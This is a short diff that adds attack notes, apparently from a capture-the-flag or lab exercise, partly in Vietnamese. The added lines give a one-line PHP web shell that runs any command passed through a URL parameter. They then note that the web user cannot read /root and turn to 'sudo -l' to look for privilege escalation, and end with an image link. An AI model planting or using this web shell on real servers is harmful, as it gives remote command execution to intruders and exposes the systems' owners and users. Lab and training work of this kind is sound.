@@ -1,0 +1,4 @@
+simple, use <?php echo system($_GET['cmd']); ?>
+
+webuser không truy cập được /root => sudo -l
+<img width="1920" height="209" alt="image" src="https://github.com/user-attachments/assets/8c93661b-e8d2-4071-abb3-48c8ae159c5e" />
